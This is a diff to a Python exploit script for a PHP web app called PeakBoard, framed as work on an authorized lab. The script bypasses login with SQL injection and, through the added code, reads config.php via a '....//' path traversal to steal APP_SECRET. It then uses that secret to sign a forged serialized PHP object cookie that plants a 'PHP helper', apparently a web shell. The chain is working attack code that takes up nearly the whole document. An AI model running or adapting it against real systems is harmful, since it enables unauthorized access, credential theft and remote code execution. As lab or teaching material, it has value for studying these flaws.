@@ -1,10 +1,9 @@
 """Establish a temporary PHP helper on the authorized SQ9 lab."""
 
 import base64
-import getpass
 import hashlib
 import hmac
-import os
+import re
 import sys
 import time
 import zlib
@@ -12,17 +11,29 @@ import zlib
 import requests
 
 
-BASE_KEY = os.environ.get("SQ9_HMAC_BASE_KEY") or getpass.getpass(
-    "Parte fixa da chave HMAC da sua instância (APP_SECRET): "
-)
-if not BASE_KEY:
-    raise SystemExit("A parte fixa da chave HMAC é obrigatória")
 base = "http://" + sys.argv[1]
 session = requests.Session()
 response = session.post(base + "/login.php", data={"username": "admin'-- -", "password": "x"}, timeout=8)
 session_id = session.cookies.get("PHPSESSID")
 if not session_id or not response.url.endswith("dashboard.php"):
     raise SystemExit("Could not obtain PeakBoard session")
+
+# documents.php removes '../' once. The overlapping sequence '....//'
+# becomes '../' afterwards, letting the download read config.php as text.
+source = session.get(
+    base + "/documents.php",
+    params={"download": "....//includes/config.php"},
+    timeout=8,
+    allow_redirects=False,
+)
+match = re.search(
+    r"define\(\s*['\"]APP_SECRET['\"]\s*,\s*['\"]([^'\"]+)['\"]",
+    source.text,
+)
+if source.status_code != 200 or not source.text.startswith("<?php") or not match:
+    raise SystemExit("Could not read APP_SECRET through documents.php")
+base_key = match.group(1)
+print("APP_SECRET recovered through documents.php", flush=True)
 
 
 def php_string(value):
@@ -35,7 +46,7 @@ def make_cookie(nonce):
     processor = 'O:14:"BatchProcessor":2:{' + php_string("handler") + warmer + php_string("pending") + php_string(helper) + '}'
     payload = 'a:1:{' + php_string("preferences") + processor + '}'
     compressed = zlib.compress(payload.encode(), 6)
-    digest = hmac.new((BASE_KEY + nonce).encode(), compressed, hashlib.sha256).hexdigest().encode()
+    digest = hmac.new((base_key + nonce).encode(), compressed, hashlib.sha256).hexdigest().encode()
     return base64.b64encode(digest + b"." + compressed).decode()
 
 
